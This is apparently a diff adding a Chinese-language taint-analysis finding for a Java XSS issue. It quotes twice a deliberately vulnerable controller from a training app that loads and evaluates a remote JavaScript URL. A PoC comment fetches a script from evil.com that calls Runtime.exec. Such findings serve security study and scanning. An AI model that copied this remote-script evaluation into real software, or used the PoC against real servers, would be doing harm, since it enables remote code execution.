@@ -1,0 +1,58 @@
+漏洞类型:java/xss
+
+完整链路:
+
+相关文件: src/main/java/com/best/hello/controller/RCE.java
+传播参数: url : String
+污点代码片段:     public String jsEngine(String url) {
+完整代码: /**
+ * @vul 调用远程js脚本程序进行封装
+ * @poc http://127.0.0.1:8888/RCE/js?url=http://evil.com/java/1.js
+ * js代码：var a = mainOutput(); function mainOutput() { var x=java.lang.Runtime.getRuntime().exec("open -a Calculator");}
+ */
+@GetMapping("/js")
+public String jsEngine(String url) {
+    try {
+        // 通过脚本名称获取
+        // ScriptEngine engine = new ScriptEngineManager().getEngineByName("JavaScript");
+        // 通过文件扩展名获取
+        ScriptEngine engine = new ScriptEngineManager().getEngineByExtension("js");
+        // Bindings：用来存放数据的容器
+        Bindings bindings = engine.getBindings(ScriptContext.ENGINE_SCOPE);
+        String payload = String.format("load('%s')", url);
+        System.out.println("[Vul] " + payload);
+        engine.eval(payload, bindings);
+        return "漏洞执行成功";
+    } catch (Exception e) {
+        return "加载远程脚本: " + url;
+    }
+}
+
+
+相关文件: src/main/java/com/best/hello/controller/RCE.java
+传播参数: ... + ...
+污点代码片段:             return "加载远程脚本: " + url;
+完整代码: /**
+ * @vul 调用远程js脚本程序进行封装
+ * @poc http://127.0.0.1:8888/RCE/js?url=http://evil.com/java/1.js
+ * js代码：var a = mainOutput(); function mainOutput() { var x=java.lang.Runtime.getRuntime().exec("open -a Calculator");}
+ */
+@GetMapping("/js")
+public String jsEngine(String url) {
+    try {
+        // 通过脚本名称获取
+        // ScriptEngine engine = new ScriptEngineManager().getEngineByName("JavaScript");
+        // 通过文件扩展名获取
+        ScriptEngine engine = new ScriptEngineManager().getEngineByExtension("js");
+        // Bindings：用来存放数据的容器
+        Bindings bindings = engine.getBindings(ScriptContext.ENGINE_SCOPE);
+        String payload = String.format("load('%s')", url);
+        System.out.println("[Vul] " + payload);
+        engine.eval(payload, bindings);
+        return "漏洞执行成功";
+    } catch (Exception e) {
+        return "加载远程脚本: " + url;
+    }
+}
+
+
